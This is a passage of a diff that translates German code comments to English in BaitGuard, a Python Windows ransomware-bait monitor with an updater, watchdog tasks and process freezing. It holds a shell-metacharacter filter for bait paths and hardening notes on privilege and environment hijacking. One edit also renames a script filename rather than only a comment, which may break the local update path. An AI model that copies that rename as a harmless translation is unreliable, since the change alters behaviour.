+        for _ in range(6000):  # cold start of the .exe (loading .NET) can take many seconds
             if win.native is not None:
                 break
             time.sleep(0.01)
@@ -2979,11 +2979,11 @@ def show_cloaked(win, fallback):
         except Exception as e:
             log(f"Fenster nicht getarnt: {e!r}")
         try:
-            win.show()  # versteckt laedt WebView2 die Seite nie: ohne show() wartet alles ewig
+            win.show()  # hidden, WebView2 never loads the page: without show() everything waits forever
         except Exception as e:
             log(f"Fenster nicht gezeigt: {e!r}")
         time.sleep(fallback)
-        bring_in(win)  # Sicherheitsnetz: ein Alarm muss erscheinen, auch wenn die Seite sich nie fertig meldet
+        bring_in(win)  # safety net: an alarm must appear even if the page never reports ready
     threading.Thread(target=run, daemon=True).start()
 
 
@@ -2996,8 +2996,8 @@ def bring_in(win):
 
 
 def resizable_frameless(win):
-    """Fenster ohne Windows-Leiste (die Seite zeichnet sie selbst im Design), aber mit Ziehen am Rand, Maximieren
-    und Andocken: Rahmen-Stil wieder an, das graue obere Rahmenband per WM_NCCALCSIZE entfernen."""
+    """Window without Windows bar (the page draws it itself in the design), but with edge dragging, maximize
+    and snapping: frame style back on, remove the gray top frame band via WM_NCCALCSIZE."""
     import ctypes.wintypes as wt
 
     class NCCALC(ctypes.Structure):
@@ -3005,7 +3005,7 @@ def resizable_frameless(win):
 
     def apply():
         try:
-            u = ctypes.WinDLL("user32", use_last_error=True)  # eigene Funktionsobjekte: andere Aufrufe bleiben unberuehrt
+            u = ctypes.WinDLL("user32", use_last_error=True)  # own function objects: other calls stay untouched
             u.GetWindowLongPtrW.restype = u.SetWindowLongPtrW.restype = ctypes.c_ssize_t
             u.GetWindowLongPtrW.argtypes = [ctypes.c_void_p, ctypes.c_int]
             u.SetWindowLongPtrW.argtypes = [ctypes.c_void_p, ctypes.c_int, ctypes.c_ssize_t]
@@ -3019,11 +3019,11 @@ def resizable_frameless(win):
 
             def proc(h, msg, wp, lp):
                 try:
-                    if msg == 0x83 and wp:  # WM_NCCALCSIZE: Fensterflaeche = Seitenflaeche, oben kein Band
+                    if msg == 0x83 and wp:  # WM_NCCALCSIZE: window area = page area, no band on top
                         p = ctypes.cast(lp, ctypes.POINTER(NCCALC)).contents
                         top = p.rgrc[0].top
                         r = u.CallWindowProcW(old, h, msg, wp, lp)
-                        if not u.IsZoomed(h):  # maximiert rechnet Windows den Bildschirmrand selbst heraus
+                        if not u.IsZoomed(h):  # when maximized Windows subtracts the screen edge itself
                             p.rgrc[0].top = top
                         return r
                 except Exception:
@@ -3037,14 +3037,14 @@ def resizable_frameless(win):
             u.SetWindowLongPtrW(hwnd, -16, style | 0x40000 | 0x10000 | 0x20000)
             u.SetWindowLongPtrW(hwnd, -4, ctypes.cast(cb, ctypes.c_void_p).value)
             u.SetWindowPos(hwnd, None, 0, 0, 0, 0, 0x27)  # NOMOVE | NOSIZE | NOZORDER | FRAMECHANGED
-            ctypes.windll.dwmapi.DwmSetWindowAttribute(ctypes.c_void_p(hwnd), 3, ctypes.byref(ctypes.c_int(1)), 4)  # kein Ein-/Ausblend-Effekt beim Oeffnen
+            ctypes.windll.dwmapi.DwmSetWindowAttribute(ctypes.c_void_p(hwnd), 3, ctypes.byref(ctypes.c_int(1)), 4)  # no fade-in/out effect when opening
         except Exception as e:
             log(f"Fensterrahmen nicht angepasst: {e!r}")
     win.events.loaded += apply
 
 
-# ---------------------------------------------------------------- Update-Fenster (statt schwarzem CMD-Fenster)
-# Reihenfolge: Titel, Schutz beenden, Dateien ersetzen, Ueberwachung aktualisieren, starten, fertig, Fehler, Schliessen
+# ---------------------------------------------------------------- update window (instead of a black CMD window)
+# Order: title, stop protection, replace files, update monitoring, start, done, error, close
 UPDATER_TEXT = {
     "en": ("Updating BaitGuard", "Stopping protection", "Replacing files", "Updating monitoring", "Starting BaitGuard",
            "Done - BaitGuard is running", "Update failed", "Close"),
@@ -3068,7 +3068,7 @@ UPDATER_TEXT = {
            "Запуск BaitGuard", "Готово – BaitGuard работает", "Не удалось обновить", "Закрыть"),
 }
 
-# Knoepfe: Pausieren, Fortsetzen, Stoppen, Hinweis bei Pause, Meldung nach Stopp
+# Buttons: pause, resume, stop, hint while paused, message after stop
 UPDATER_BTN = {
     "en": ("Pause installation", "Resume installation", "Stop installation", "Paused - protection stays off until you resume or stop.",
            "Stopped - the old version is running again"),
@@ -3141,9 +3141,9 @@ function fin(ok,txt){document.getElementById('ctl').style.display='none';var m=d
 
 
 def updater_mode(exe_dir):
-    """Aus welchem Ordner laeuft der Updater? 'public' = admin-geschuetzter Update-Ordner, 'local' = eigener Build im
-    Benutzerordner (nur Entwicklung), sonst None. Nur der eigene Ordner zaehlt: BaitGuard.exe --updater installiert
-    nie ein fremdes Verzeichnis, auch wenn jemand es dem Aufruf mitgibt."""
+    """Which folder does the updater run from? 'public' = admin-protected update folder, 'local' = own build in the
+    user folder (development only), else None. Only our own folder counts: BaitGuard.exe --updater never
+    installs a foreign directory, even if someone passes it to the call."""
     def norm(p):
         return os.path.normcase(os.path.abspath(p))
     d = norm(exe_dir)
@@ -3157,7 +3157,7 @@ def updater_mode(exe_dir):
 
 
 def run_updater():
-    """Ersetzt Program Files durch den Ordner, aus dem diese .exe laeuft - mit eigenem Fenster statt CMD."""
+    """Replaces Program Files with the folder this .exe runs from - with its own window instead of CMD."""
     for k in [k for k in os.environ if k.upper().startswith("WEBVIEW2_")]:
         del os.environ[k]
     import psutil
@@ -3183,7 +3183,7 @@ def run_updater():
     cur_proc = [None]
 
     def freeze_child(on):
-        """Laufenden Kindprozess (robocopy, schtasks ...) sofort anhalten bzw. weiterlaufen lassen."""
+        """Suspend a running child process (robocopy, schtasks ...) right away or let it continue."""
         p = cur_proc[0]
         if p is None or p.poll() is not None:
             return
@@ -3223,12 +3223,12 @@ def run_updater():
                 pass
 
     def sh(args, timeout=120):
-        go.wait()  # pausiert: nichts Neues starten
+        go.wait()  # paused: start nothing new
         p = subprocess.Popen(args, stdout=subprocess.PIPE, stderr=subprocess.PIPE, stdin=subprocess.DEVNULL,
                              creationflags=subprocess.CREATE_NO_WINDOW)
         cur_proc[0] = p
         if not go.is_set():
-            freeze_child(True)  # Pause kam genau zwischen Warten und Start
+            freeze_child(True)  # pause came exactly between waiting and start
         active = 0.0
         while True:
             try:
@@ -3236,7 +3236,7 @@ def run_updater():
                 break
             except subprocess.TimeoutExpired:
                 if go.is_set():
-                    active += 0.2  # Pausenzeit zaehlt nicht zum Zeitlimit
+                    active += 0.2  # pause time does not count toward the time limit
                 if active >= timeout:
                     p.kill()
                     raise
@@ -3244,19 +3244,19 @@ def run_updater():
         return p.returncode
 
     def ui(code):
-        if win.events.loaded.is_set():  # evaluate_js wartet sonst ewig auf die Seite: das Update darf nie haengen
+        if win.events.loaded.is_set():  # otherwise evaluate_js waits forever for the page: the update must never hang
             try:
                 win.evaluate_js(code)
             except Exception as e:
                 log(f"Update-Fenster: {e!r}")
 
     def to_front():
-        """Fenster kurz ganz nach vorn (auch ueber Spiele), damit man das Update bemerkt; danach normal, ein Klick aufs Spiel legt es dahinter."""
+        """Bring the window briefly to the very front (even over games) so the update gets noticed; then normal, a click on the game puts it behind."""
         try:
             u = ctypes.WinDLL("user32")
             u.SetWindowPos.argtypes = [ctypes.c_void_p, ctypes.c_void_p, ctypes.c_int, ctypes.c_int, ctypes.c_int, ctypes.c_int, ctypes.c_uint]
             h = win.native.Handle.ToInt64()
-            u.keybd_event(0x12, 0, 0, 0); u.keybd_event(0x12, 0, 2, 0)  # Alt-Tipp: Windows erlaubt dann den Vordergrund-Wechsel
+            u.keybd_event(0x12, 0, 0, 0); u.keybd_event(0x12, 0, 2, 0)  # Alt tap: Windows then allows the foreground switch
             u.SetForegroundWindow(ctypes.c_void_p(h))
             u.SetWindowPos(h, ctypes.c_void_p(-1), 0, 0, 0, 0, 0x53)  # HWND_TOPMOST, NOMOVE|NOSIZE|SHOWWINDOW|NOACTIVATE
             threading.Timer(3.0, lambda: u.SetWindowPos(h, ctypes.c_void_p(-2), 0, 0, 0, 0, 0x13)).start()  # HWND_NOTOPMOST
@@ -3273,11 +3273,11 @@ def run_updater():
 
     def stop():
         try:
-            open(CLEAN_EXIT, "w").close()  # sauber beendet: beim naechsten Start kein Abschuss-Alarm
-            mark_updater()  # Datenordner nur fuer Admins schreibbar: der Waechter kennt so den Updater
+            open(CLEAN_EXIT, "w").close()  # clean exit: no kill alarm at the next start
+            mark_updater()  # data folder writable by admins only: this way the watchdog knows the updater
         except OSError:
             pass
-        sh([sysexe("schtasks.exe"), "/change", "/tn", "BaitGuard", "/disable"])  # Waechter-Aufgabe darf die alte Version nicht neu starten
+        sh([sysexe("schtasks.exe"), "/change", "/tn", "BaitGuard", "/disable"])  # the watchdog task must not restart the old version
         sh([sysexe("schtasks.exe"), "/end", "/tn", "BaitGuard"])
         me = os.getpid()
         for p in psutil.process_iter(["name", "pid"]):
@@ -3290,9 +3290,9 @@ def run_updater():
 
     def copy():
         if sh([sysexe("robocopy.exe"), src, PROGRAM_DIR, "/MIR", "/R:3", "/W:1", "/NFL", "/NDL", "/NJH", "/NJS"], 600) >= 8:
-            raise RuntimeError("robocopy")  # 0-7 = Erfolg (auch: nichts zu kopieren), ab 8 = Fehler
+            raise RuntimeError("robocopy")  # 0-7 = success (also: nothing to copy), 8 and up = error
 
-    def monitoring():  # nur lokal: Sysmon-Konfiguration und eigene Haertung aus dem Entwicklungsordner
+    def monitoring():  # local only: Sysmon config and own hardening from the development folder
         sm, cfg = os.path.join(repo, "sysmon", "Sysmon64.exe"), os.path.join(repo, "sysmon-config.xml")
         if os.path.isfile(sm) and os.path.isfile(cfg):
             have = sh([sysexe("sc.exe"), "query", "Sysmon64"]) == 0
@@ -3303,18 +3303,18 @@ def run_updater():
 
     def start():
         sh([sysexe("schtasks.exe"), "/change", "/tn", "BaitGuard", "/enable"])
-        if sh([sysexe("schtasks.exe"), "/run", "/tn", "BaitGuard"]) != 0:  # Aufgabe fehlt (z. B. nach Deinstallation): direkt starten
+        if sh([sysexe("schtasks.exe"), "/run", "/tn", "BaitGuard"]) != 0:  # task missing (e.g. after uninstall): start directly
             subprocess.Popen([os.path.join(PROGRAM_DIR, "BaitGuard.exe")], cwd=PROGRAM_DIR, close_fds=True,
                              creationflags=subprocess.DETACHED_PROCESS | subprocess.CREATE_NEW_PROCESS_GROUP)
         time.sleep(1.5)
 
     def work():
-        show_cloaked(win, 8)  # erst hier: die Oberflaeche laeuft, das Fenster existiert
+        show_cloaked(win, 8)  # only here: the UI is running, the window exists
         if not win.events.loaded.wait(30):
             bring_in(win)
             log("Update-Fenster laedt nicht - Update laeuft trotzdem weiter")
         ui("init(%s)" % json.dumps({"title": T[0], "labels": labels, "close": T[7], "btn": B}))
-        time.sleep(0.15)  # ein paar Bilder zeichnen lassen, dann erst zeigen
+        time.sleep(0.15)  # let a few frames draw, only then show
         bring_in(win)
         to_front()
         note(f"Update gestartet ({mode}) aus {src}")
@@ -3322,19 +3322,19 @@ def run_updater():
             steps = [stop, copy] + ([monitoring] if mode == "local" else []) + [start]
             copied = False
             for i, fn in enumerate(steps):
-                ui(f"step({i},'run')")  # schon vor dem Warten sichtbar: bei Pause zeigt genau dieser Schritt das Pause-Zeichen
-                go.wait()  # Pause: zwischen den Schritten warten
+                ui(f"step({i},'run')")  # visible before waiting: when paused, exactly this step shows the pause sign
+                go.wait()  # pause: wait between steps
                 if stopped.is_set() and not copied:
                     note("Update vom Nutzer gestoppt - alte Version wird wieder gestartet")
                     ui(f"step({i},'')")
                     if i > 0:
-                        start()  # Schutz war schon aus: Waechter-Aufgabe wieder an, alte Dateien sind unveraendert
+                        start()  # protection was already off: watchdog task back on, old files are unchanged
                     ui("fin(true,%s)" % json.dumps(B[4]))
                     time.sleep(2.5)
                     win.destroy()
                     return
                 if stopped.is_set() and fn is not start and fn is not copy:
-                    continue  # nach dem Kopieren nur noch starten (halb installiert waere schlechter)
+                    continue  # after copying only start (half installed would be worse)
                 step(i, fn)
                 copied = copied or fn is copy
             ui("fin(true,%s)" % json.dumps(T[5]))
@@ -3352,11 +3352,11 @@ SHOW_EVENT = "Global\\BaitGuard-Show"
 
 
 def signal_show():
-    """Laufende (Admin-)Instanz bitten, ihr Fenster zu zeigen. Sie startet evtl. gerade erst: bis 30 s warten."""
+    """Ask the running (admin) instance to show its window. It may just be starting: wait up to 30 s."""
     k32 = ctypes.WinDLL("kernel32", use_last_error=True)
     k32.OpenEventW.restype = ctypes.c_void_p
     k32.SetEvent.argtypes = k32.CloseHandle.argtypes = [ctypes.c_void_p]
-    # wir duerfen nach vorne (vom Nutzer/Setup gestartet): dieses Recht an die laufende Instanz weitergeben
+    # we may come to the front (started by user/setup): pass this right on to the running instance
     ctypes.windll.user32.AllowSetForegroundWindow(ctypes.c_uint32(0xFFFFFFFF))  # ASFW_ANY
     for _ in range(60):
         h = k32.OpenEventW(0x0002, False, SHOW_EVENT)  # EVENT_MODIFY_STATE
@@ -3369,12 +3369,12 @@ def signal_show():
 
 
 def run_gui():
-    # WEBVIEW2_*-Variablen stehen in HKCU (jeder Nutzer schreibbar) und koennten den Browser des
-    # ADMIN-Prozesses auf eine fremde exe/Debug-Schnittstelle umlenken. Vor dem Laden entfernen.
+    # WEBVIEW2_* variables live in HKCU (writable by every user) and could redirect the browser of the
+    # ADMIN process to a foreign exe/debug interface. Remove them before loading.
     for _k in [k for k in os.environ if k.upper().startswith("WEBVIEW2_")]:
         del os.environ[_k]
 
-    # nur eine Instanz (Autostart + Doppelklick auf die .bat wuerden sonst doppelt laufen)
+    # only one instance (autostart + double click on the .bat would otherwise run twice)
     k32 = ctypes.WinDLL("kernel32", use_last_error=True)
     k32.CreateMutexW.restype = ctypes.c_void_p
     k32.OpenEventW.restype = k32.CreateEventW.restype = ctypes.c_void_p
@@ -3382,12 +3382,12 @@ def run_gui():
     k32.WaitForSingleObject.argtypes = [ctypes.c_void_p, ctypes.c_uint32]
     k32.CreateMutexW(None, False, "Global\\BaitGuard")
     if ctypes.get_last_error() == 183 and other_instance_running():  # ERROR_ALREADY_EXISTS
-        if "--show" in sys.argv:  # Startmenue/Setup: laufendes BaitGuard soll sein Fenster zeigen
+        if "--show" in sys.argv:  # Start menu/setup: running BaitGuard should show its window
             signal_show()
         return
-    # sofort anlegen, nicht erst nach dem Auslegen der Koeder: sonst geht ein --show-Zuruf verloren
+    # create right away, not only after placing the baits: otherwise a --show call gets lost
     show_ev = k32.CreateEventW(None, False, False, SHOW_EVENT)
-    # erst nach dem Instanz-Check laden: ein --show-Zuruf soll nicht auf pythonnet/WebView warten
+    # load only after the instance check: a --show call should not wait for pythonnet/WebView
     import webview
     import psutil
     events = queue.Queue()
@@ -3396,7 +3396,7 @@ def run_gui():
         secure_data_dir()
         load_settings()
         install_program()
-        set_audit(True)  # einmal beim Start vollstaendig setzen (auch "Handleaenderung")
+        set_audit(True)  # set fully once at startup (also "Handle Manipulation")
         state, problems = install_baits()
     except Exception as e:
         msgbox(f"Koeder konnten nicht ausgelegt werden:\n{e}")
@@ -3409,26 +3409,26 @@ def run_gui():
             set_autostart(True)
         except Exception as e:
             log(f"Autostart einrichten fehlgeschlagen: {e}")
-    # PowerShell + ScheduledTasks-Modul brauchen 1-2 s: nicht vor dem Dashboard abwarten
+    # PowerShell + ScheduledTasks module need 1-2 s: do not wait for them before the dashboard
     threading.Thread(target=autostart, daemon=True).start()
     watcher.start()
     try:
         with open(LAST_SEEN) as f:
             since = datetime.datetime.strptime(f.read().strip(), "%Y-%m-%dT%H:%M:%S.%fZ")
         since = since.replace(tzinfo=datetime.timezone.utc)
-        # Letztes Lebenszeichen nach dem PC-Start, aber kein sauberes Beenden -> jemand hat BaitGuard abgeschossen
+        # Last sign of life after PC start, but no clean exit -> someone killed BaitGuard
         if not os.path.exists(CLEAN_EXIT) and since.timestamp() > psutil.boot_time():
             watcher.report("BaitGuard", f"wurde um ca. {since.astimezone():%H:%M} Uhr unerwartet beendet "
                                         "(abgemeldet? sonst hat es jemand abgeschossen)")
         watcher.planned_stop = os.path.exists(CLEAN_EXIT)
         watcher.replay_since(since)
     except (OSError, ValueError):
-        pass  # erster Start: nichts nachzumelden
+        pass  # first start: nothing to replay
     except Exception as e:
         log(f"Nachmelden fehlgeschlagen: {e!r}")
     if os.path.exists(CLEAN_EXIT):
         os.remove(CLEAN_EXIT)
-    beat()  # sofort ticken: die Minuten-Aufgabe soll diese frische Instanz nicht fuer haengend halten
+    beat()  # tick right away: the per-minute task should not think this fresh instance is hung
     threading.Thread(target=heartbeat_loop, daemon=True).start()
     threading.Thread(target=guard_loop, args=(watcher,), daemon=True).start()
     threading.Thread(target=frozen_watch, args=(watcher,), daemon=True).start()
@@ -3441,14 +3441,14 @@ def run_gui():
         return translate(t, cur_lang())
 
     def tr_row(r):
-        """Zeilen bleiben intern deutsch, Uebersetzung erst bei der Ausgabe: Sprachwechsel wirkt sofort auf alles."""
+        """Rows stay German internally, translation only on output: a language switch affects everything at once."""
         if cur_lang() == "de":
             return r
         return dict(r, what=tr(r["what"]), action=tr(r["action"]),
                     object=r["object"] if r["pid"] else tr(r["object"]), obj=r["obj"] if r["pid"] else tr(r["obj"]))
     page = open(UI_FILE, encoding="utf-8").read()
     sysmon_on, defender_on = bool(watcher.sysmon_sub), bool(watcher.defender_sub)
-    rows, alerts, alert_wins = [], {}, {}  # Zeilen fuer die Liste; offene Meldungs-Fenster
+    rows, alerts, alert_wins = [], {}, {}  # rows for the list; open message windows
     flags = {"alarm": False, "unseen": False, "seq": 0}
     lock = threading.Lock()
 
@@ -3460,21 +3460,21 @@ def run_gui():
         tray.title = TRAY_TEXT[cur_lang()][4 if on else 3]
 
     def close_alert(aid):
-        """Meldung erledigt. Letzte offene Meldung + nichts mehr eingefroren -> Schild wieder gruen."""
+        """Message done. Last open message + nothing frozen anymore -> shield green again."""
         w = alert_wins.pop(aid, None)
         alerts.pop(aid, None)
         if w:
             try:
                 w.destroy()
             except Exception:
-                pass  # schon zu
+                pass  # already closed
         if not FROZEN and not flags["unseen"] and not alert_wins:
             set_alarm(False)
 
     def alert(row):
-        # hoechstens 3 Fenster gleichzeitig, der Rest steht in der Liste (sonst Fenster-Flut)
+        # at most 3 windows at once, the rest is in the list (otherwise a window flood)
         if len(alert_wins) >= 3:
-            flags["unseen"] = True  # Alarm ohne Fenster: Schild bleibt rot, bis von Hand zurueckgesetzt
+            flags["unseen"] = True  # alarm without window: shield stays red until reset by hand
             return
         aid = row["id"]
         alerts[aid] = row
@@ -3488,22 +3488,22 @@ def run_gui():
         w.events.closed += lambda: close_alert(aid) if aid in alert_wins else None
 
     def fit_alert(aid, content_h):
-        """Fensterhoehe = Inhalt + Titelleiste/Rahmen (Fenstergroesse umfasst beides), ohne Scrollleiste."""
+        """Window height = content + title bar/frame (window size includes both), without scrollbar."""
         w = alert_wins.get(aid)
         if not w or not w.native:
             return
         f = w.native
         chrome = (f.Height - f.ClientSize.Height) / (getattr(f, "_scale", 1) or 1)
         w.resize(520, int(min(max(content_h + chrome, 240), 760)))
-        time.sleep(0.15)  # nach der Groessenaenderung neu malen lassen, sonst ~0,1 s schwarz
-        bring_in(w)  # Inhalt steht und passt: jetzt erst zeigen
+        time.sleep(0.15)  # let it repaint after resizing, otherwise ~0.1 s black
+        bring_in(w)  # content is ready and fits: only now show it
 
     def pick_folder():
         r = main.create_file_dialog(webview.FileDialog.FOLDER, directory=os.environ.get("USERPROFILE", ""))
         return r[0] if r else ""
 
     def bait_change(change):
-        """Aenderung und sofortiges Neu-Auslegen ohne Ueberschneidung mit der 15-s-Selbstpruefung."""
+        """Change and immediate re-placing without overlapping the 15 s self-check."""
         with GUARD_LOCK:
             try:
                 err = change()
@@ -3512,13 +3512,13 @@ def run_gui():
                     watcher.update(state)
                     for problem in problems:
                         watcher.report(*problem)
-            except Exception as e:  # auch pywintypes.error (kein OSError)
+            except Exception as e:  # also pywintypes.error (not an OSError)
                 log(f"Koeder-Aenderung fehlgeschlagen: {e!r}")
                 return "error"
         return err
 
     def notify(row):
-        """Windows-Benachrichtigung unten rechts, verschwindet von selbst."""
+        """Windows notification at the bottom right, disappears by itself."""
         row = tr_row(row)
         text = (f"{row['prog']}: {row['what']}" if row["pid"] else f"{row['object']} {row['what']}")
         if row["allowable"]:
@@ -3529,15 +3529,15 @@ def run_gui():
             log(f"Benachrichtigung fehlgeschlagen: {e!r}")
 
     def run_test():
-        # cmd.exe liest den Koeder selbst ("type") und wartet dann 60 s -> wird eingefroren
+        # cmd.exe reads the bait itself ("type") and then waits 60 s -> gets frozen
         baits = [x["path"] for x in load_state()]
         if not baits:
             return
         p0 = baits[0]
-        if re.search(r'[&|<>^"%\r\n]', p0):  # Pfad mit Shell-Sonderzeichen nie an cmd geben
+        if re.search(r'[&|<>^"%\r\n]', p0):  # never pass a path with shell special characters to cmd
             log(f"Test abgebrochen - verdaechtiger Koederpfad: {p0!r}")
             return
-        # Liste statt Shell-Zeichenkette: der Pfad ist ein eigenes Argument und wird nicht als Befehl gedeutet
+        # list instead of a shell string: the path is its own argument and is not interpreted as a command
         subprocess.Popen([sysexe("cmd.exe"), "/d", "/c", "type", p0, "&", "ping", "-n", "60", "127.0.0.1"],
                          creationflags=subprocess.CREATE_NO_WINDOW)
 
@@ -3555,7 +3555,7 @@ def run_gui():
     def check_update():
         try:
             tag, zip_url, sha_url = latest_release()
-        except Exception as e:  # offline, GitHub-Limit: still weiter, naechster Versuch morgen
+        except Exception as e:  # offline, GitHub limit: continue silently, next try tomorrow
             log(f"Info: Update-Pruefung fehlgeschlagen: {e!r}")
             return None
         newer = version_tuple(tag) > version_tuple(VERSION) and zip_url and sha_url
@@ -3563,8 +3563,8 @@ def run_gui():
         return flags["update"]
 
     def wait_for_updater(folder, timeout=120):
-        """Startet der Updater wirklich? Wird die Windows-Abfrage abgelehnt, kommt keiner: dann nicht ewig
-        "Update laeuft" zeigen. Erkennung: Abfrage-Fenster (consent.exe) ist zu und kein Updater laeuft."""
+        """Does the updater really start? If the Windows prompt is declined, none comes: then do not show
+        "Update running" forever. Detection: prompt window (consent.exe) is closed and no updater runs."""
         folder = os.path.normcase(os.path.abspath(folder)) + "\\"
         end, seen, gone = time.time() + timeout, False, None
         while time.time() < end:
@@ -3573,7 +3573,7 @@ def run_gui():
                 n = (p.info["name"] or "").lower()
                 names.append(n)
                 if n == "baitguard.exe" and os.path.normcase(p.info["exe"] or "").startswith(folder):
-                    hide_main()  # nur das Update-Fenster soll sichtbar sein
+                    hide_main()  # only the update window should be visible
                     return True
             if "consent.exe" in names:
                 seen, gone = True, None
@@ -3592,23 +3592,23 @@ def run_gui():
                 return TRAY_TEXT[cur_lang()][7]
             log(f"Update auf {upd['tag']} gestartet")
             try:
-                hide_main()  # nur das Update-Fenster soll sichtbar sein
+                hide_main()  # only the update window should be visible
                 install_update(upd["zip"], upd["sha"])
             except Exception as e:
                 log(f"Update fehlgeschlagen: {e!r}")
                 return str(e)
             return ""
         repo = os.path.join(os.environ.get("USERPROFILE", ""), "BaitGuard")
-        # Ein lokaler Build liegt im Benutzerordner: jedes Programm des Benutzers koennte die .exe dort austauschen.
-        # Nie direkt aus BaitGuard (Admin) starten, sonst bekaeme fremder Code Admin-Rechte ohne UAC-Abfrage.
-        # Updates von GitHub (oben) laufen ohne Abfrage: sie liegen im Admin-Ordner und sind per Pruefsumme geprueft.
-        cmd = next((p for p in (os.path.join(repo, "BaitGuard-Update.lnk"), os.path.join(repo, "update-und-sysmon.cmd"))
-                    if os.path.exists(p)), os.path.join(repo, "BaitGuard-Update.lnk"))  # Verknuepfung: eigenes Fenster
+        # A local build lives in the user folder: every program of the user could replace the .exe there.
+        # Never start it directly from BaitGuard (admin), otherwise foreign code would get admin rights without a UAC prompt.
+        # Updates from GitHub (above) run without a prompt: they live in the admin folder and are verified by checksum.
+        cmd = next((p for p in (os.path.join(repo, "BaitGuard-Update.lnk"), os.path.join(repo, "update-and-sysmon.cmd"))
+                    if os.path.exists(p)), os.path.join(repo, "BaitGuard-Update.lnk"))  # .lnk file: own window
         if not os.path.exists(cmd):
             return f"Update-Datei nicht gefunden:\n{cmd}"
         log("Update gestartet (lokales Skript, Windows fragt nach Admin-Rechten)")
-        # Das Skript liegt im Benutzerordner: jedes Programm des Benutzers koennte es veraendern. Deshalb nie
-        # direkt aus BaitGuard (Admin) starten, sondern ueber den Explorer als normaler Benutzer -> UAC-Abfrage.
+        # The script lives in the user folder: every program of the user could change it. So never
+        # start it directly from BaitGuard (admin), but via Explorer as a normal user -> UAC prompt.
         subprocess.Popen([os.path.join(os.environ.get("SystemRoot", "C:\Windows"), "explorer.exe"), cmd])
         if not cmd.endswith(".lnk"):
             return ""
@@ -3617,7 +3617,7 @@ def run_gui():
     def quit_app():
         STOPPING.set()
         try:
-            open(CLEAN_EXIT, "w").close()  # sauber beendet: beim naechsten Start kein Abschuss-Alarm
+            open(CLEAN_EXIT, "w").close()  # clean exit: no kill alarm at the next start
         except OSError:
             pass
         tray.stop()
@@ -3628,7 +3628,7 @@ def run_gui():
                 pass
 
     class Api:
-        """Alles, was das Fenster (JavaScript) aufrufen darf. Werte aus dem Fenster gelten als unsicher."""
+        """Everything the window (JavaScript) may call. Values from the window count as untrusted."""
 
         def state(self, since=0):
             since = since if isinstance(since, int) else 0
@@ -3648,7 +3648,7 @@ def run_gui():
                 fit_alert(aid, int(h))
 
         def window_ctl(self, what):
-            """Knoepfe der eigenen Titelleiste (Hauptfenster). Antwort: 'max' oder 'norm'."""
+            """Buttons of the custom title bar (main window). Answer: 'max' or 'norm'."""
             if what == "min":
                 main.minimize()
             elif what == "max":
@@ -3666,14 +3666,14 @@ def run_gui():
             except OSError as e:
                 log(f"Sprache nicht gespeichert: {e!r}")
             tray.update_menu()
-            set_alarm(flags["alarm"])  # Tooltip in der neuen Sprache
+            set_alarm(flags["alarm"])  # tooltip in the new language
             log(f"Sprache: {value}")
             return cur_lang()
 
         def close_alert(self, aid):
             close_alert(aid)
 
-        # ---- Koeder verwalten. Ordner kommen aus dem Windows-Dialog, Pfade werden gegen baits.json geprueft.
+        # ---- Manage baits. Folders come from the Windows dialog, paths are checked against baits.json.
         def bait_list(self):
             return {"kinds": {k: n for k, (n, _) in BAIT_KINDS.items()},
                     "baits": [{"path": x["path"], "movable": not x.get("root") and bool(bait_kind(x["path"]))}
@@ -3698,7 +3698,7 @@ def run_gui():
             return bait_change(lambda: save_json(RETIRED, []) or "")
 
         def resume(self, pid):
-            # nur von uns eingefrorene Prozesse: andere PIDs koennten schon jemand anderem gehoeren
+            # only processes frozen by us: other PIDs could already belong to someone else
             if pid not in FROZEN:
                 return ""
             try:
@@ -3749,7 +3749,7 @@ def run_gui():
             scan_pc()
 
         def open_log(self):
-            if os.path.exists(LOG):  # fester Editor: die .log-Verknuepfung steht in HKCU, jedes Programm koennte sie umbiegen
+            if os.path.exists(LOG):  # fixed editor: the .log association lives in HKCU, any program could redirect it
                 subprocess.Popen([sysexe("notepad.exe"), LOG])
 
         def reset_alarm(self):
@@ -3765,14 +3765,14 @@ def run_gui():
             quit_app()
 
         def delete_all_baits(self):
-            """Alle Koeder weg, BaitGuard laeuft weiter (andere Schutzfunktionen bleiben); zurueck ueber "Standard-Koeder zurueckholen"."""
+            """All baits gone, BaitGuard keeps running (other protections stay); restore via "Restore default baits"."""
             def change():
                 errs = [delete_bait(x["path"]) for x in load_state()]
                 return next((e for e in errs if e and e != "gone"), "")
             return bait_change(change)
 
         def add_allowed(self):
-            """Programm selbst waehlen. Pfad aus dem Windows-Dialog, nie vom Fenster; nur signierte (wie "Immer erlauben")."""
+            """Pick a program yourself. Path from the Windows dialog, never from the window; only signed ones (like "Always allow")."""
             r = main.create_file_dialog(webview.FileDialog.OPEN, file_types=("EXE (*.exe)",))
             path = r[0] if r else ""
             if not path:
@@ -3795,7 +3795,7 @@ def run_gui():
             if not row:
                 return ""
             try:
-                allow_program(row["process"])  # Pfad aus eigener Liste, nie vom Fenster
+                allow_program(row["process"])  # path from our own list, never from the window
             except OSError as e:
                 return str(e)
             log(f"Immer erlaubt: {row['process']}")
@@ -3815,7 +3815,7 @@ def run_gui():
 
         def save_settings(self, data):
             old = dict(SETTINGS)
-            load_settings({**SETTINGS, **data} if isinstance(data, dict) else SETTINGS)  # prueft Typen/Werte
+            load_settings({**SETTINGS, **data} if isinstance(data, dict) else SETTINGS)  # checks types/values
             try:
                 save_json(SETTINGS_FILE, SETTINGS)
             except OSError as e:
@@ -3829,7 +3829,7 @@ def run_gui():
     api = Api()
 
     def _bridge():
-        """Nur diese Methoden fuer JavaScript freigeben (Wrapper mit *args: kein Durchgriff auf Interna)."""
+        """Expose only these methods to JavaScript (wrapper with *args: no access to internals)."""
         out = []
         for _n in dir(api):
             if _n.startswith("_"):
@@ -3847,7 +3847,7 @@ def run_gui():
         win.expose(*bridge)
 
     def pump():
-        """Ereignisse -> Liste/Meldungs-Fenster; einmal pro Stunde: Wochenbericht faellig?"""
+        """Events -> list/message windows; once per hour: weekly report due?"""
         checked = 0.0
         while not STOPPING.is_set():
             try:
@@ -3867,11 +3867,11 @@ def run_gui():
                            "reaction": ev["reaction"], "frozen": ev["frozen"], "alarm": is_alarm,
                            "allowable": bool(ev.get("allowable"))}
                     rows.append(row)
-                    del rows[:-500]  # nicht endlos wachsen
+                    del rows[:-500]  # do not grow forever
                 quiet = ev.get("popup") or (is_alarm and not ev["frozen"] and row["action"] in TOAST_ACTIONS)
                 if quiet:
                     notify(row)
-                elif is_alarm:  # Infos nur in die Liste, kein Fenster
+                elif is_alarm:  # infos only into the list, no window
                     alert(row)
             if GITHUB_REPO and time.time() - flags.get("upd_checked", 0) >= 86400:
                 flags["upd_checked"] = time.time()
